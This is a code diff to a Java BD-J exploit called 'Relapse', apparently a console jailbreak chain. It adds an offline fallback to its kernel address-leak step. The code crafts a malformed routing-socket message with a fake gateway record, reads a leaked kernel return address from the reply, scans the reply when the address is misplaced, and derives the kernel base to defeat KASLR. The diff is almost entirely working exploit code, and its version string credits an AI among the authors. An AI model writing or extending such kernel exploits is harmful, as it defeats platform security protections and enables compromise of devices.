@@ -23,7 +23,7 @@ public class Relapse {
 /* constants                                                             */
 /* ===================================================================== */
 
-private static final String VERSION_STRING = "BD-J Relapse 1.0 by EchoStretch, zecoxao, Claude";
+private static final String VERSION_STRING = "BD-J Relapse 1.0 by EchoStretch, zecoxao, Claude\nAutoload and offline by rdmrocha";
 
 private static final int AF_UNIX = 1;
 private static final int AF_INET = 2;
@@ -648,15 +648,29 @@ private static int[] firstInterfaceAddress() {
     return octets;
 }
 
+private static boolean isExpectedRet(long value, int retLow16) {
+    return (value >>> 32) == 0xFFFFFFFFL && (value & 0xFFFF) == (retLow16 & 0xFFFF);
+}
+
 private static void leakKernelBase() {
     final int DST_LEN = 88;
-    final int AUTHOR = 152 + sockaddrLen(DST_LEN);
-    final int MSG_LEN = AUTHOR + 256;
     final int AUTHOR_INDEX = 6;
     final int RET_SLOT = 184;
 
+    /* Fully offline fallback, ported from itsPLK's ps5-y2jb-autoloader
+     * (8a3ad8f), modeled on ufm42's wobkot fix (a1d5b0a): when no interface
+     * has an address, send a real 16-byte sockaddr_in for 127.0.0.1 plus a
+     * fake gateway record (rtm_addrs = RTA_DST | RTA_GATEWAY | RTA_AUTHOR =
+     * 0x43) instead of the interface-address record, so the kernel's route
+     * handling stays on a path that works without an active network. */
     int[] dst = firstInterfaceAddress();
-    if (dst == null) throw new RuntimeException("kaslr: no interface has an address");
+    final boolean offline = dst == null;
+    if (offline) Status.println("kaslr: no interface address, trying offline routing shape");
+
+    final int ADDR_OFF = 152;
+    final int GW_OFF = ADDR_OFF + (offline ? 16 : 0);
+    final int AUTHOR = GW_OFF + (offline ? DST_LEN : sockaddrLen(DST_LEN));
+    final int MSG_LEN = AUTHOR + 256;
 
     int fd = socket(AF_ROUTE, SOCK_RAW, 0);
     if (fd < 0) throw new RuntimeException("kaslr: routing socket is gated");
@@ -671,16 +685,26 @@ private static void leakKernelBase() {
     writeU8(msg, 1, (MSG_LEN >>> 8) & 0xFF);
     writeU8(msg, 2, 5);
     writeU8(msg, 3, 0x04);
-    writeU32(msg, 12, 0x41);
+    writeU32(msg, 12, offline ? 0x43 : 0x41);
     writeU32(msg, 20, 0x1234);
-    writeU8(msg, 152, DST_LEN);
-    writeU8(msg, 153, AF_INET);
-    int ip = (dst[3] << 24) | (dst[2] << 16) | (dst[1] << 8) | dst[0];
-    writeU32(msg, 156, ip);
+    if (offline) {
+        writeU8(msg, ADDR_OFF + 0, 16);           /* sa_len */
+        writeU8(msg, ADDR_OFF + 1, AF_INET);      /* sa_family */
+        writeU8(msg, ADDR_OFF + 2, 0);            /* sin_port */
+        writeU8(msg, ADDR_OFF + 3, 0);
+        writeU32(msg, ADDR_OFF + 4, 0x0100007F);  /* 127.0.0.1 */
+        writeU8(msg, GW_OFF + 0, DST_LEN);        /* fake gateway record */
+        writeU8(msg, GW_OFF + 1, AF_INET);
+    } else {
+        writeU8(msg, ADDR_OFF + 0, DST_LEN);
+        writeU8(msg, ADDR_OFF + 1, AF_INET);
+        int ip = (dst[3] << 24) | (dst[2] << 16) | (dst[1] << 8) | dst[0];
+        writeU32(msg, ADDR_OFF + 4, ip);
+    }
     writeU8(msg, AUTHOR + 0, 255);
     writeU8(msg, AUTHOR + 1, AF_INET6);
     if (write(fd, msg, MSG_LEN) < 0) {
-        throw new RuntimeException("kaslr: routing socket rejected the request");
+        throw new RuntimeException("kaslr: routing socket rejected the request" + (offline ? " (offline shape)" : ""));
     }
 
     long reply = alloc(4096);
@@ -703,15 +727,45 @@ private static void leakKernelBase() {
         }
         cursor += sockaddrLen(readU8(reply, cursor));
     }
-    if (author == 0 || author + 200 > len) {
-        throw new RuntimeException("kaslr: reply carries no author record");
-    }
-
     long retStatic = off.kaslrRetStatic;
     int retLow16 = off.kaslrRetLow16;
-    long ret = readU64(reply, author + RET_SLOT);
-    if ((ret >>> 32) != 0xFFFFFFFFL || (ret & 0xFFFF) != (retLow16 & 0xFFFF)) {
-        throw new RuntimeException("kaslr: author+" + RET_SLOT + " = 0x" + Long.toHexString(ret) + " is not the expected return address");
+
+    long ret = 0;
+    boolean sawRet = false;
+    if (author == 0 || author + 200 > len) {
+        if (!offline) throw new RuntimeException("kaslr: reply carries no author record");
+    } else {
+        ret = readU64(reply, author + RET_SLOT);
+        sawRet = true;
+    }
+
+    if (!isExpectedRet(ret, retLow16)) {
+        /* Offline shape only: the kernel may place the leak at a different
+         * offset in the reply. Scan the whole reply and only accept it when
+         * exactly one value matches the strict kernel-address signature, so a
+         * wrong kbase can never be computed from an ambiguous match. The
+         * online path keeps its original fail-fast behavior. */
+        if (!offline) {
+            throw new RuntimeException("kaslr: author+" + RET_SLOT + " = 0x" + Long.toHexString(ret) + " is not the expected return address");
+        }
+        long found = 0;
+        int hits = 0;
+        for (int at = 0; at + 8 <= len; at++) {
+            long value = readU64(reply, at);
+            if (isExpectedRet(value, retLow16)) {
+                hits++;
+                found = value;
+                if (hits > 1) break;
+            }
+        }
+        if (hits != 1) {
+            String detail = sawRet ? "author+" + RET_SLOT + " = 0x" + Long.toHexString(ret)
+                : (author == 0 ? "the reply carries no author record" : "the reply is too short");
+            throw new RuntimeException("kaslr: " + detail
+                + " does not hold the expected return address (scan hits: " + hits + ")");
+        }
+        Status.println("kaslr: return address recovered by full-reply scan");
+        ret = found;
     }
 
     kbase = (ret - retStatic);
